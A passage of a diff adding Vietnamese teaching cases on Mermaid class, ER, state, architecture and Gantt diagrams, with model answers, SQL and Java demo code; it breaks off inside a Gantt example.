+            - *Biên 1:* `Order` cũng giữ `customerId` / tham chiếu tới `Customer` tồn tại độc lập với đơn hàng. Hãy thêm `Customer "1" <-- "0..*" Order : places` (hoặc `Order --> "1" Customer`) để phân biệt ngay với `*--` của `OrderLine`.
+            - *Biên 2:* Khi cần biểu diễn lớp `Generic` như `List<OrderLine>` trong Mermaid `classDiagram`, luôn dùng dấu ngã `~` (`List~OrderLine~`) thay vì `<OrderLine>` để tránh nhầm với thẻ XML/stereotype.
+        readmeRelated: {anchorList: []}
+      - index: 1
+        situation: "Một dự án Java chuẩn bị refactor tầng persistence và dùng class diagram để giải thích OrderService phụ thuộc OrderRepository interface; sơ đồ chỉ vẽ hai lớp implementation cụ thể khiến không thấy ranh giới abstraction. Người học cần đánh giá cách thể hiện interface, dependency và realization đủ rõ để hỗ trợ review kiến trúc."
+        resolve: "Bổ sung thực thể OrderRepository được gắn stereotype <<interface>> vào giữa sơ đồ classDiagram, vẽ mũi tên phụ thuộc nét đứt (OrderService ..> OrderRepository : uses) từ lớp nghiệp vụ tới interface, và vẽ mũi tên hiện thực (JpaOrderRepository ..|> OrderRepository : implements) từ các lớp cài đặt cụ thể lên interface đó. Nhờ làm nổi bật ranh giới trừu tượng này, người review thấy ngay việc thay đổi hoặc mở rộng tầng persistence không làm thay đổi OrderService."
+        knowledge: "Giá trị của kiến trúc phân tách tầng và Dependency Inversion nằm ở lớp trừu tượng (interface/port) đứng giữa bên gọi và bên triển khai. Trong Mermaid classDiagram, kết hợp stereotype <<interface>>, mũi tên phụ thuộc (..>) và mũi tên hiện thực (..|>) giúp thể hiện minh bạch hợp đồng trừu tượng thay vì chỉ vẽ cặp phụ thuộc trực tiếp giữa các lớp cụ thể."
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ
+          - **Nguyên nhân gốc rễ:** Bỏ qua nút `<<interface>>` khi vẽ sơ đồ thiết kế refactor, nối thẳng `OrderService --> JpaOrderRepository`, làm người review kiến trúc thấy `OrderService` bị khóa chặt vào JPA/SQL cụ thể.
+          - **Phản ví dụ che khuất Dependency Inversion:**
+            - Nếu vẽ `OrderService --> JpaOrderRepository` và `OrderService --> JdbcOrderRepository`, người đọc hiểu nhầm tầng nghiệp vụ phải phụ thuộc cả hai implementation thay vì chỉ phụ thuộc vào một abstraction duy nhất.
+
+          ### 2. Hiện vật thực hành: `classDiagram` Thể hiện Interface, Dependency & Realization + Mã Java
+          Đưa `<<interface>> OrderRepository` vào trung tâm sơ đồ để thể hiện rõ ranh giới đảo ngược phụ thuộc:
+
+          ```mermaid
+          classDiagram
+              class OrderService {
+                  -OrderRepository repository
+                  +placeOrder(orderId) void
+              }
+              class OrderRepository {
+                  <<interface>>
+                  +save(orderId) void
+                  +exists(orderId) boolean
+              }
+              class JpaOrderRepository {
+                  +save(orderId) void
+                  +exists(orderId) boolean
+              }
+              class InMemoryOrderRepository {
+                  +save(orderId) void
+                  +exists(orderId) boolean
+              }
+
+              OrderService ..> OrderRepository : uses
+              JpaOrderRepository ..|> OrderRepository : implements
+              InMemoryOrderRepository ..|> OrderRepository : implements
+          ```
+
+          ```java
+          import java.util.HashSet;
+          import java.util.Set;
+
+          public class RepositoryAbstractionDemo {
+              interface OrderRepository {
+                  void save(String orderId);
+                  boolean exists(String orderId);
+              }
+
+              static class InMemoryOrderRepository implements OrderRepository {
+                  private final Set<String> store = new HashSet<>();
+                  @Override public void save(String orderId) { store.add(orderId); }
+                  @Override public boolean exists(String orderId) { return store.contains(orderId); }
+              }
+
+              static class OrderService {
+                  private final OrderRepository repository;
+                  OrderService(OrderRepository repository) { this.repository = repository; }
+                  void placeOrder(String orderId) { repository.save(orderId); }
+              }
+
+              public static void main(String[] args) {
+                  OrderRepository repo = new InMemoryOrderRepository();
+                  var svc = new OrderService(repo);
+                  svc.placeOrder("ORD-77");
+                  if (!repo.exists("ORD-77")) {
+                      throw new AssertionError("Order not persisted through abstraction");
+                  }
+                  System.out.println("PASS: OrderService decoupled via OrderRepository interface.");
+              }
+          }
+          ```
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+          - **Lệnh kiểm chứng:**
+            ```bash
+            javac RepositoryAbstractionDemo.java && java RepositoryAbstractionDemo
+            npx -y @mermaid-js/mermaid-cli -i docs/diagrams/repo-dip.mmd -o build/repo-dip.svg
+            ```
+          - **Case biên tự thực hành:**
+            - *Biên 1:* Lưu ý trong `OrderService` giữ tham chiếu trường `private final OrderRepository repository` — có thể dùng `OrderService --> OrderRepository : depends on` (hoặc `..>`) tùy nhấn mạnh association trường dữ liệu hay dependency tham số, miễn luôn trỏ tới `<<interface>>` chứ **không trỏ tới lớp concrete**.
+            - *Biên 2:* Khi refactor thêm lớp adapter mới như `RedisOrderRepository`, chỉ cần bổ sung một mũi tên `RedisOrderRepository ..|> OrderRepository` mà không chạm bất kỳ mũi tên nào nối tới `OrderService`.
+        readmeRelated: {anchorList: []}
+      - index: 2
+        situation: "Một đội phân tích database cho dịch vụ bán lẻ vẽ ER diagram có Customer, Order và OrderItem, nhưng quan hệ Customer–Order được ghi một–một dù một khách đặt nhiều đơn. Nhóm cần kiểm tra cardinality, tính tùy chọn và các trường hợp không có dữ liệu trước khi dùng sơ đồ làm cơ sở cho schema."
+        resolve: "Điều chỉnh ký hiệu quan hệ trong erDiagram thành một–nhiều có xét tính tùy chọn thực tế: sử dụng Customer ||--o{ Order : places để biểu diễn một khách hàng có thể đặt từ 0 đến nhiều đơn hàng (chấp nhận khách hàng mới đăng ký chưa phát sinh đơn nào), và Order ||--|{ OrderItem : contains nếu mỗi đơn hợp lệ bắt buộc có ít nhất một dòng hàng. Rà soát cả hai đầu quan hệ về số lượng tối thiểu (0 hay 1) và tối đa (1 hay nhiều) trước khi dùng ER diagram viết script tạo bảng và ràng buộc khóa."
+        knowledge: "Ký hiệu Crow's Foot trong Mermaid erDiagram mã hóa đồng thời hai thông tin: tính tùy chọn tối thiểu (o cho 0, | cho 1) và bội số tối đa (| cho một, { cho nhiều). Ghi sai cardinality từ một–nhiều thành một–một dẫn tới đặt ràng buộc UNIQUE sai trên khóa ngoại hoặc thiết kế sai trường hợp biên khi đối tượng chưa có dữ liệu liên kết."
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ
+          - **Nguyên nhân gốc rễ:** Dùng sai ký hiệu đầu nối Crow's Foot trong `erDiagram` (`CUSTOMER ||--|| ORDER`), đánh đồng quan hệ 1–N tùy chọn thành 1–1 bắt buộc.
+          - **Phản ví dụ gây lỗi thiết kế schema SQL:**
+            - Nếu kỹ sư DB đọc nhầm `||--||` rồi tạo cột `customer_id BIGINT UNIQUE NOT NULL` trong bảng `orders`, khách hàng chỉ đặt được **duy nhất 1 đơn hàng trong suốt vòng đời** — đơn hàng thứ hai bị DB từ chối với lỗi `duplicate key value violates unique constraint`.
+
+          ### 2. Hiện vật thực hành: `erDiagram` Đúng Crow's Foot Cardinality + DDL SQL Đối ứng
+          Sửa lại đầy đủ bội số tối thiểu (`0` vs `1`) và tối đa (`1` vs `nhiều`) ở cả hai đầu quan hệ:
+
+          ```mermaid
+          erDiagram
+              CUSTOMER ||--o{ ORDER : "places (0..N)"
+              ORDER ||--|{ ORDER_ITEM : "contains (1..N)"
+
+              CUSTOMER {
+                  bigint id PK
+                  string email UK
+              }
+              ORDER {
+                  bigint id PK
+                  bigint customer_id FK
+                  string status
+              }
+              ORDER_ITEM {
+                  bigint id PK
+                  bigint order_id FK
+                  string sku
+                  int quantity
+              }
+          ```
+
+          ```sql
+          -- DDL SQL tương ứng với cardinality 1-N (không đặt UNIQUE trên customer_id!)
+          CREATE TABLE customers (
+              id BIGINT PRIMARY KEY,
+              email VARCHAR(255) NOT NULL UNIQUE
+          );
+          CREATE TABLE orders (
+              id BIGINT PRIMARY KEY,
+              customer_id BIGINT NOT NULL REFERENCES customers(id),
+              status VARCHAR(32) NOT NULL
+          );
+          CREATE TABLE order_items (
+              id BIGINT PRIMARY KEY,
+              order_id BIGINT NOT NULL REFERENCES orders(id),
+              sku VARCHAR(64) NOT NULL,
+              quantity INT NOT NULL CHECK (quantity > 0)
+          );
+          ```
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+          - **Lệnh kiểm chứng render & đối chiếu ràng buộc:**
+            ```bash
+            npx -y @mermaid-js/mermaid-cli -i docs/diagrams/retail-er.mmd -o build/retail-er.svg
+            ```
+            Xác nhận 3 ca biên nghiệp vụ trên ER diagram: (1) Khách mới chưa có đơn (`0` bên `o{`) hợp lệ; (2) Một khách đặt 2 đơn (`N` bên `o{`) hợp lệ; (3) Một đơn không có dòng hàng nào không hợp lệ theo ký hiệu `|{` (1..N).
+          - **Case biên tự thực hành:**
+            - *Biên 1:* Nếu hệ thống cho phép khách vãng lai (Guest Checkout) đặt đơn mà chưa có tài khoản `CUSTOMER`, đầu phía `CUSTOMER` phải đổi từ `||` sang `|o` (`CUSTOMER |o--o{ ORDER`) và `customer_id` trong SQL chuyển sang cho phép `NULL`.
+            - *Biên 2:* Khi tách `ORDER_ITEM` liên kết tới bảng `PRODUCT`, biểu diễn thêm `PRODUCT ||--o{ ORDER_ITEM : "referenced by"` vì một sản phẩm mới có thể chưa từng được đặt mua (`0..N`).
+        readmeRelated: {anchorList: []}
+      - index: 3
+        situation: "Một nhóm chuyển thiết kế dữ liệu từ tài liệu văn bản sang Mermaid ER diagram nhưng bỏ qua khóa chính, khóa ngoại và ý nghĩa trường mã nghiệp vụ; đội tích hợp hiểu sai trường được dùng để liên kết hai bảng. Người học cần xác định thông tin quan trọng cần biểu diễn để ER diagram phục vụ trao đổi hợp đồng dữ liệu."
+        resolve: "Bổ sung đầy đủ khối thuộc tính vào từng thực thể trong erDiagram kèm kiểu dữ liệu, gắn nhãn ràng buộc PK (Primary Key), FK (Foreign Key), UK (Unique Key) và ghi chú giải nghĩa ngắn trong dấu ngoặc kép cho các trường mã nghiệp vụ dễ gây nhầm lẫn (ví dụ bigint id PK, string customer_code UK \"Mã hiển thị nghiệp vụ\", bigint customer_id FK \"Liên kết tới Customer.id\"). Quy định mọi ER diagram dùng làm hợp đồng tích hợp dữ liệu bắt buộc chỉ rõ cột khóa nào thực sự làm khóa nối giữa các bảng."
+        knowledge: "ER diagram phục vụ trao đổi hợp đồng dữ liệu cần vượt qua mức sơ đồ khái niệm đơn thuần bằng cách hiển thị rõ các thuộc tính khóa (PK, FK, UK) và chú thích ngữ nghĩa trường dữ liệu. Việc phân biệt tường minh giữa khóa đại diện kỹ thuật (surrogate key) và mã nghiệp vụ (business key) giúp ngăn đội tích hợp join sai trường hoặc phụ thuộc vào mã nghiệp vụ có thể thay đổi."
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ
+          - **Nguyên nhân gốc rễ:** Vẽ ER diagram ở mức ý niệm quá sơ sài (chỉ có tên bảng và đường nối, thiếu thuộc tính `PK`, `FK`, `UK` và giải nghĩa mã nghiệp vụ).
+          - **Phản ví dụ đội tích hợp join sai cột:**
+            - Bảng `CUSTOMER` có `id` (`BIGINT PK`) và `customer_code` (`VARCHAR UK`, VD `"CUST-HCM-01"`).
+            - Vì ER diagram không ghi rõ cột khóa nối, đội báo cáo BI tưởng `ORDERS.customer_ref` nối vào `CUSTOMER.id`, hoặc đội đối tác lại lấy `customer_code` (vốn có thể đổi khi chuyển chi nhánh) làm khóa ngoại lưu cứng -> dữ liệu join ra `0` dòng hoặc sai chủ thể.
+
+          ### 2. Hiện vật thực hành: `erDiagram` Hợp đồng Dữ liệu Đầy đủ `PK / FK / UK` & Ghi chú Ngữ nghĩa
+          Bổ sung khối thuộc tính đầy đủ kiểu dữ liệu, nhãn khóa và chú thích phân biệt khóa kỹ thuật với mã nghiệp vụ:
+
+          ```mermaid
+          erDiagram
+              CUSTOMER ||--o{ INVOICE : "receives (join via Customer.id)"
+
+              CUSTOMER {
+                  bigint id PK "Surrogate primary key dùng để join nội bộ"
+                  string customer_code UK "Mã nghiệp vụ hiển thị cho CSKH (không dùng làm FK)"
+                  string tax_id UK "Mã số thuế doanh nghiệp"
+              }
+              INVOICE {
+                  bigint id PK "Surrogate primary key"
+                  bigint customer_id FK "Khóa ngoại trỏ trực tiếp tới CUSTOMER.id"
+                  string invoice_no UK "Số hóa đơn phát hành theo năm"
+                  bigint total_vnd "Tổng tiền trước thuế"
+              }
+          ```
+
+          | Quy tắc ER Hợp đồng Dữ liệu | Ý nghĩa bắt buộc kiểm tra |
+          | :--- | :--- |
+          | Mọi thực thể có ít nhất 1 `PK` | Xác định rõ khóa đại diện bất biến (`id`) |
+          | Mọi quan hệ có trường `FK` tường minh | Không để người đọc tự đoán cột nối giữa hai bảng |
+          | Phân biệt `UK` mã nghiệp vụ | Ghi chú rõ `"không dùng làm FK"` nếu mã nghiệp vụ có thể thay đổi |
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+          - **Lệnh kiểm chứng:**
+            ```bash
+            npx -y @mermaid-js/mermaid-cli -i docs/diagrams/contract-er.mmd -o build/contract-er.svg
+            ```
+            Xác nhận trên SVG xuất ra hiển thị đủ 3 cột: Kiểu dữ liệu, Tên cột + Nhãn `PK/FK/UK`, và Chú thích trong ngoặc kép `"..."`.
+          - **Case biên tự thực hành:**
+            - *Biên 1:* Trong phiên bản Mermaid `erDiagram`, mỗi thuộc tính chỉ hỗ trợ 1 nhãn khóa chính thức (`PK`, `FK`, `UK`), hoặc `PK,FK` cho khóa phức hợp ở bảng trung gian N-N (ví dụ `ORDER_PROMOTION` có `bigint order_id PK,FK` và `bigint promo_id PK,FK`). Hãy kiểm tra cú pháp `PK,FK` với phiên bản `mmdc` đang dùng.
+            - *Biên 2:* Khi xuất hợp đồng dữ liệu cho đối tác ngoài qua API, chỉ định rõ trường nào là Public External ID (ví dụ `uuid public_id UK`) để không làm lộ `bigint id` tăng dần nội bộ.
+        readmeRelated: {anchorList: []}
+  - groupID: 4
+    groupName: "State Diagram, Sơ đồ Kiến trúc và Kế hoạch Gantt"
+    cases:
+      - index: 0
+        situation: "Một ứng dụng xử lý đơn hàng có trạng thái NEW, PAID, PACKED, SHIPPED và CANCELLED, nhưng state diagram vẽ đường chuyển trực tiếp từ CANCELLED sang SHIPPED mà không có sự kiện hoặc điều kiện bảo vệ. Nhóm cần đánh giá tính hợp lệ của chuyển trạng thái và sự tương ứng giữa sơ đồ với quy tắc nghiệp vụ."
+        resolve: "Loại bỏ ngay đường chuyển bất hợp lệ CANCELLED --> SHIPPED trong stateDiagram-v2, đưa CANCELLED (và trạng thái hoàn tất giao hàng) nối về trạng thái kết thúc [*] để khẳng định tính không thể đảo ngược của đơn đã hủy. Đồng thời bổ sung nhãn đầy đủ theo mẫu sự_kiện [điều_kiện_bảo_vệ] cho mọi mũi tên chuyển trạng thái hợp lệ còn lại và đối chiếu trực tiếp từng chuyển dịch với logic state machine trong mã nguồn khi review."
+        knowledge: "Trong mô hình máy trạng thái hữu hạn (FSM), mọi chuyển dịch hợp lệ phải xác định rõ trạng thái nguồn, sự kiện kích hoạt, điều kiện bảo vệ (guard) và trạng thái đích; trạng thái kết thúc (terminal state như CANCELLED) không được phép chuyển tiếp sang luồng xử lý chính. Đường chuyển thiếu nhãn hoặc sai bất biến nghiệp vụ trong stateDiagram-v2 sẽ làm sai lệch hợp đồng hành vi giữa tài liệu và mã."
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ
+          - **Nguyên nhân gốc rễ:** Vẽ chuyển trạng thái thiếu kiểm soát bất biến FSM: cho phép đường chuyển ngược từ trạng thái kết thúc `CANCELLED` nhảy thẳng sang `SHIPPED` mà không có sự kiện hay điều kiện bảo vệ (`guard`).
+          - **Phản ví dụ gây lỗi nghiêm trọng trong hệ thống đơn hàng:**
+            - Nhân viên kho bấm giao đơn đã bị khách hủy hoàn tiền trước đó -> nếu tài liệu cho phép `CANCELLED --> SHIPPED` và code không chặn, kho vẫn xuất hàng miễn phí cho đơn đã hoàn tiền.
+
+          ### 2. Hiện vật thực hành: `stateDiagram-v2` Chuẩn FSM + Mã Java Kiểm chứng Chuyển trạng thái
+          Loại bỏ chuyển dịch bất hợp lệ, gắn đủ `sự_kiện [điều_kiện_bảo_vệ]` và đóng trạng thái kết thúc về `[*]`:
+
+          ```mermaid
+          stateDiagram-v2
+              [*] --> NEW : createOrder()
+              NEW --> PAID : paymentSucceeded [amountValid]
+              NEW --> CANCELLED : cancelOrder [beforePayment]
+              PAID --> PACKED : packItems [stockReserved]
+              PAID --> CANCELLED : cancelAndRefund [notYetPacked]
+              PACKED --> SHIPPED : dispatchCarrier [waybillIssued]
+              SHIPPED --> [*]
+              CANCELLED --> [*]
+          ```
+
+          ```java
+          import java.util.Map;
+          import java.util.Set;
+
+          public class OrderStateMachineDemo {
+              enum State { NEW, PAID, PACKED, SHIPPED, CANCELLED }
+
+              private static final Map<State, Set<State>> ALLOWED = Map.of(
+                  State.NEW, Set.of(State.PAID, State.CANCELLED),
+                  State.PAID, Set.of(State.PACKED, State.CANCELLED),
+                  State.PACKED, Set.of(State.SHIPPED),
+                  State.SHIPPED, Set.of(),
+                  State.CANCELLED, Set.of()
+              );
+
+              static State transition(State from, State to) {
+                  if (!ALLOWED.getOrDefault(from, Set.of()).contains(to)) {
+                      throw new IllegalStateException("Illegal transition: " + from + " -> " + to);
+                  }
+                  return to;
+              }
+
+              public static void main(String[] args) {
+                  if (transition(State.NEW, State.PAID) != State.PAID) throw new AssertionError();
+                  try {
+                      transition(State.CANCELLED, State.SHIPPED);
+                      throw new AssertionError("Should reject CANCELLED -> SHIPPED");
+                  } catch (IllegalStateException expected) {
+                      System.out.println("PASS: Blocked illegal transition -> " + expected.getMessage());
+                  }
+              }
+          }
+          ```
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+          - **Lệnh kiểm chứng:**
+            ```bash
+            javac OrderStateMachineDemo.java && java OrderStateMachineDemo
+            npx -y @mermaid-js/mermaid-cli -i docs/diagrams/order-state.mmd -o build/order-state.svg
+            ```
+          - **Case biên tự thực hành:**
+            - *Biên 1:* Nếu thực tế kho có thao tác "đóng gói xong nhưng khách báo hủy trước khi bàn giao shipper" (`PACKED --> CANCELLED`), phải có quy trình nghiệp vụ rõ ràng (nhập lại kho + hoàn tiền) và thể hiện `[beforeCarrierPickup]` trên cạnh trước khi cho phép chuyển, thay vì mở tự do.
+            - *Biên 2:* Mọi mũi tên trong `stateDiagram-v2` không có nhãn `: event [guard]` phải bị đánh dấu lỗi trong checklist review tài liệu.
+        readmeRelated: {anchorList: []}
+      - index: 1
+        situation: "Một nhóm mô tả lifecycle tác vụ nền bằng state diagram nhưng không thể hiện trạng thái kết thúc và trường hợp timeout; tác vụ đã thất bại vẫn xuất hiện như đang chạy trên dashboard. Người học cần xác định các trạng thái, sự kiện và đường kết thúc cần được làm rõ trước khi triển khai hệ thống theo tài liệu."
+        resolve: "Hoàn thiện đầy đủ mô hình vòng đời trong stateDiagram-v2 bằng cách bổ sung các trạng thái kết quả và ngoại lệ gồm SUCCEEDED, FAILED và TIMED_OUT, định nghĩa rõ chuyển dịch RUNNING --> TIMED_OUT : hết thời gian thực thi và RUNNING --> FAILED : lỗi không thể thử lại (cùng nhánh retry về QUEUED nếu chính sách cho phép), rồi nối tất cả trạng thái kết thúc về [*]. Đảm bảo dashboard và worker bám sát các chuyển dịch timeout này để cập nhật đúng trạng thái tác vụ."
+        knowledge: "Một vòng đời tác vụ nền đầy đủ trong stateDiagram-v2 phải có đường thoát xác định từ mọi trạng thái đang xử lý (RUNNING) sang trạng thái kết thúc [*] cho cả trường hợp thành công, lỗi lẫn quá thời gian chờ (timeout). Bỏ sót nhánh timeout trong thiết kế trạng thái là nguyên nhân phổ biến khiến tác vụ bị treo vĩnh viễn ở trạng thái đang chạy khi worker gặp sự cố."
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ
+          - **Nguyên nhân gốc rễ:** Thiết kế `stateDiagram-v2` chỉ vẽ luồng lý tưởng (`QUEUED --> RUNNING --> DONE`), thiếu trạng thái ngoại lệ (`TIMED_OUT`, `FAILED`), thiếu cơ chế retry có giới hạn và không có đường thoát kết thúc `[*]`.
+          - **Phản ví dụ tác vụ treo "Đang chạy" mãi mãi trên Dashboard:**
+            - Worker bị OOM kill hoặc treo I/O khi đang ở `RUNNING`. Do trong sơ đồ và hợp đồng trạng thái không định nghĩa chuyển dịch `RUNNING --> TIMED_OUT : leaseExpired` hay bộ quét timeout, dashboard hiển thị tác vụ `"Đang chạy..."` suốt 3 ngày liền.
+
+          ### 2. Hiện vật thực hành: `stateDiagram-v2` Đầy đủ Vòng đời Tác vụ Nền + Ma trận Chuyển trạng thái
+          Bổ sung đủ các trạng thái kết quả (`SUCCEEDED`, `TIMED_OUT`, `FAILED`), nhánh retry có giới hạn và điểm thoát `[*]`:
+
+          ```mermaid
+          stateDiagram-v2
+              [*] --> QUEUED : enqueueJob()
+              QUEUED --> RUNNING : workerClaim [leaseGranted]
+              RUNNING --> SUCCEEDED : taskCompleted
+              RUNNING --> TIMED_OUT : executionTimeout [leaseExpired]
+              RUNNING --> FAILED : fatalError [nonRetryable]
+              TIMED_OUT --> QUEUED : scheduleRetry [attempt < maxRetries]
+              TIMED_OUT --> FAILED : retriesExhausted [attempt >= maxRetries]
+              SUCCEEDED --> [*]
+              FAILED --> [*]
+          ```
+
+          | Trạng thái nguồn | Sự kiện & Điều kiện | Trạng thái đích | Hành động bắt buộc của Dashboard/Worker |
+          | :--- | :--- | :--- | :--- |
+          | `RUNNING` | `executionTimeout [leaseExpired]` | `TIMED_OUT` | Bộ quét (sweeper) thu hồi lease và cập nhật DB |
+          | `TIMED_OUT` | `scheduleRetry [attempt < 3]` | `QUEUED` | Tăng `attempt`, xếp hàng thử lại |
+          | `TIMED_OUT` / `RUNNING` | `retriesExhausted` / `fatalError` | `FAILED` | Ngừng hẳn, hiển thị mã lỗi lên Dashboard, bắn alert |
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+          - **Lệnh kiểm chứng:**
+            ```bash
+            npx -y @mermaid-js/mermaid-cli -i docs/diagrams/job-lifecycle.mmd -o build/job-lifecycle.svg
+            ```
+            Kiểm tra đồ thị có đường đi tới `[*]` từ mọi trạng thái non-terminal và không tồn tại trạng thái `RUNNING` nào thiếu nhánh thoát lỗi/timeout.
+          - **Case biên tự thực hành:**
+            - *Biên 1:* Người dùng bấm nút **Hủy (Cancel)** khi tác vụ đang nằm ở `QUEUED` hoặc đang `RUNNING`. Hãy bổ sung trạng thái `CANCELLED --> [*]` và các mũi tên chuyển vào từ `QUEUED` và `RUNNING`.
+            - *Biên 2:* Worker cũ vừa bị đánh dấu `TIMED_OUT` và worker mới đang chạy lại job đó, nhưng worker cũ bất ngờ hồi phục và gửi kết quả muộn. Hãy bổ sung điều kiện guard `[leaseTokenMatches]` trên cạnh `RUNNING --> SUCCEEDED` để chặn ghi đè dữ liệu.
+        readmeRelated: {anchorList: []}
+      - index: 2
+        situation: "Một sản phẩm có gateway, service thanh toán, service kho và message broker; nhóm muốn dùng một flowchart Mermaid để trình bày kiến trúc nhưng đặt tất cả class nội bộ, endpoint và event vào cùng một mức chi tiết. Đội kiến trúc cần phân tích cách thể hiện ranh giới thành phần và mức trừu tượng phù hợp với người đọc."
+        resolve: "Phân tách sơ đồ theo các cấp độ trừu tượng (tương tự mô hình C4) thay vì dồn mọi chi tiết vào một flowchart duy nhất: giữ sơ đồ tổng quan cấp Container chỉ hiển thị API Gateway, Payment Service, Inventory Service, Message Broker và nhãn giao thức/sự kiện chính trao đổi qua lại, dùng khối subgraph để thể hiện ranh giới triển khai hoặc bounded context; các chi tiết endpoint và class nội bộ của từng service đưa vào sơ đồ thành phần riêng trong tài liệu của service đó."
+        knowledge: "Sơ đồ kiến trúc hiệu quả phải duy trì cùng một mức trừu tượng trong một khung nhìn (như tách biệt mức Container và mức Component trong mô hình C4). Việc trộn lẫn thành phần hạ tầng cấp cao với chi tiết class nội bộ trong cùng một flowchart Mermaid làm mất đi ranh giới kiến trúc và khiến người đọc khó nắm bức tranh tổng thể."
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ
+          - **Nguyên nhân gốc rễ:** Vi phạm nguyên tắc đồng nhất mức trừu tượng (Mixed Abstraction Levels) — trộn lẫn thực thể cấp Container/Infrastructure (`API Gateway`, `Kafka`) với thực thể cấp Class/Code (`PaymentController.java`, `JpaStockRepo`) trong cùng một khung nhìn.
+          - **Phản ví dụ sơ đồ "nồi lẩu thập cẩm":**
+            - Một sơ đồ có tới 35 hộp gồm Gateway, 12 endpoint REST chi tiết, 15 class Java nội bộ, 3 bảng DB và Message Broker -> người đọc không nhìn thấy ranh giới service hay luồng giao tiếp liên dịch vụ cốt lõi.
+
+          ### 2. Hiện vật thực hành: Sơ đồ Kiến trúc Tách Tầng C4 (Container Overview + Component Detail Link)
+          Giữ sơ đồ kiến trúc tổng quan sạch sẽ ở **đúng một mức trừu tượng (Container Level)** bằng `flowchart LR` và `subgraph`:
+
+          ```mermaid
+          flowchart LR
+              Client(["Web / Mobile App"]) -->|"HTTPS / REST"| Gateway["API Gateway"]
+
+              subgraph CoreBoundary["Internal Platform Boundary (Private VPC)"]
+                  Gateway -->|"REST / JWT"| PaySvc["Payment Service"]
+                  Gateway -->|"REST / JWT"| InvSvc["Inventory Service"]
+                  PaySvc -->|"Publish: OrderPaid"| Broker[("Message Broker (Kafka)")]
+                  Broker -->|"Consume: OrderPaid"| InvSvc
+                  PaySvc --> PayDB[("Payment DB")]
+                  InvSvc --> InvDB[("Inventory DB")]
+              end
+          ```
+
+          | Cấp độ sơ đồ (C4 Model) | Đối tượng xuất hiện | Vị trí lưu trữ tài liệu |
+          | :--- | :--- | :--- |
+          | **Level 2: Container View (Sơ đồ trên)** | Gateway, Microservices, Broker, Databases & giao thức/sự kiện giữa chúng | `README.md` gốc của hệ thống |
+          | **Level 3: Component / Class View** | Controllers, Domain Services, Repositories nội bộ của **riêng** `Payment Service` | `services/payment/docs/architecture.md` |
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+          - **Tiêu chí kiểm chứng Review Sơ đồ Kiến trúc:**
+            1. Rà soát mọi nút trong sơ đồ tổng quan: 100% nút đều cùng cấp độ (ứng dụng/dịch vụ/kho lưu trữ/broker), **không xuất hiện tên class nội bộ hay đường dẫn URI chi tiết từng hàm**.
+            2. Chạy `npx -y @mermaid-js/mermaid-cli -i docs/architecture-c4-container.mmd -o build/arch-container.svg` xác nhận sơ đồ gọn gàng, rõ ranh giới `CoreBoundary`.
+          - **Case biên tự thực hành:**
+            - *Biên 1:* Khi hệ thống mở rộng thêm dịch vụ `Notification Service` tiêu thụ sự kiện `OrderPaid` từ Kafka, bạn chỉ cần thêm đúng 1 hộp `NotifSvc` và 1 mũi tên từ `Broker` trên sơ đồ Container mà không làm rối chi tiết các service khác.
+            - *Biên 2:* Nếu công cụ tài liệu hỗ trợ cú pháp `C4Container` thử nghiệm của Mermaid, hãy đối chiếu xem renderer đích (GitHub/Docusaurus) có hỗ trợ ổn định chưa; nếu chưa, dùng `flowchart LR` + `subgraph` như trên là lựa chọn tương thích cao nhất.
+        readmeRelated: {anchorList: []}
+      - index: 3
+        situation: "Một kế hoạch phát hành sáu tuần được trình bày bằng Gantt Mermaid, nhưng các công việc kiểm thử và migrate dữ liệu đều đặt ngày cố định dù phụ thuộc kết quả triển khai backend; thay đổi một mốc làm kế hoạch mất nhất quán. Nhóm cần đánh giá quan hệ phụ thuộc, milestone và khả năng duy trì lịch khi tiến độ thay đổi."
+        resolve: "Loại bỏ các ngày bắt đầu cố định ở những đầu việc nối tiếp trong sơ đồ gantt, thay thế bằng ID tác vụ và quan hệ phụ thuộc tương đối qua từ khóa after (ví dụ Kiểm thử tích hợp :test1, after backend1, 5d và Migrate dữ liệu :mig1, after test1, 2d), đồng thời đánh dấu các điểm nghiệm thu quan trọng bằng milestone (Đóng băng phát hành :milestone, m1, after mig1, 0d). Chỉ giữ ngày bắt đầu cố định cho công việc khởi đầu kế hoạch để toàn bộ biểu đồ tự động cập nhật khi thời lượng một công việc thay đổi."
+        knowledge: "Trong cú pháp gantt của Mermaid, gán ngày dương lịch cứng cho từng tác vụ rời rạc sẽ cắt đứt mối liên hệ nhân-quả của lịch trình và buộc người bảo trì phải tính lại thủ công mọi dòng khi có trễ hạn. Sử dụng định danh tác vụ, từ khóa phụ thuộc after và các milestone giúp lịch trình tự động dịch chuyển nhất quán theo chuỗi phụ thuộc."
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ
+          - **Nguyên nhân gốc rễ:** Gán ngày dương lịch cứng cho mọi dòng trong biểu đồ `gantt` thay vì khai báo ID tác vụ và chuỗi phụ thuộc tương đối bằng từ khóa `after`.
+          - **Phản ví dụ mất nhất quán lịch trình:**
+            ```text
+            Triển khai Backend : 2026-11-02, 10d
+            Kiểm thử tích hợp  : 2026-11-12, 5d
+            ```
+            Khi Backend trễ thành `15d` (`2026-11-17` mới xong), thanh `Kiểm thử tích hợp` vẫn bắt đầu ngày `11-12` (chồng ngược lên lúc Backend chưa xong) vì không nối bằng `after`.
+
+          ### 2. Hiện vật thực hành: Biểu đồ `gantt` Chuỗi Phụ thuộc `after` & `milestone`
+          Chỉ cố định ngày khởi đầu cho task đầu tiên; mọi task nối tiếp dùng ID + `after`, đánh dấu mốc nghiệm thu bằng `:milestone`:
+
+          ```mermaid
+          gantt
+              title Kế hoạch Phát hành 6 Tuần (Phụ thuộc Tương đối)
+              dateFormat YYYY-MM-DD
+              excludes weekends
+
+              section Phát triển & Tích hợp
+              Thiết kế & Chốt hợp đồng API :design1, 2026-11-02, 5d
+              Triển khai Backend & DB      :backend1, after design1, 10d
